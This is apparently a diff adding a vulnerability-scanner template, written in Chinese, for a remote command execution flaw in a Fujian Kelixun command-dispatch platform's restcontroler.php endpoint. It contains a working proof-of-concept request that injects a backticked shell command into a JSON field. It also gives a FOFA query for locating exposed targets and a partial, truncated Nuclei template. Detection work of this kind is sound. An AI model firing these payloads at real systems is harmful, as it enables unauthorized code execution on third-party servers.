@@ -1,0 +1,109 @@
+Id:
+VulnIde: 'vuln-Tss-0970-2'
+Name: '福建科立讯通信指挥调度管理平台 restcontroler存在RCE漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/restapi/restcontroler.php?request=conference/mute_member'
+    PostData: |-
+      {"members":"all","id":"`id > test123.txt`"}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)uid=\d+\([^)]{0,32}\)\s+gid=\d+\([^)]{0,32}\)'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Fofa语法
+
+  app=指挥调度管理平台
+
+  漏洞POC
+
+  执行id命令写入txt
+
+  POST /restapi/restcontroler.php?request=conference/mute_member HTTP/1.1
+
+  Host: 
+
+  User-Agent: Moziilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.212 Safari/537.36
+
+  Connection: close
+
+  Content-Length: 63
+
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+
+  Accept-Encoding: gzip
+
+  {"members":"all","id":"`id > test123.txt`"}
+
+  得到结果
+
+  GET /restapi/test123.txt HTTP/1.1
+
+  Host: 
+
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:79.0) Gecko/20100101 Firefox/79.0
+
+  Connection: close
+
+  Cookie: PHPSESSID=0207599ad5f9d5b3ac76396ffa8909bc
+
+  Accept-Encoding: gzip
+
+  Nuclei脚本
+
+  id: zhihuidiaodu-restapi-restcontroler-rce
+
+  info:
+
+  name: 指挥调度管理平台restcontroler.php RCE
+
+  author: unknow
+
+  severity: critical
+
+  tags: zhihuidiaodu, rce
+
+  metadata:
+
+  fofa-query: app="指挥调度管理平台"
+
+  verified: true
+
+  max-request: 2
+
+  http:
+
+  - raw:
+
+  - |
+
+  POST /restapi/restcontroler.php?request=conference/mute_member HTTP/1.1
+
+  Host: {{Hostname}}
+
+  User-Agent: Moziilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.
+  【判定依据】响应体出现 `id` 命令的完整输出结构 `uid=数字(用户名) gid=数字(组名)`——这是命令真的被执行并回显的硬证据。
+  【已知边界】已用正则限定到真实输出格式（裸 `uid=` 会被任意页面命中，故不用）；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-40539）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
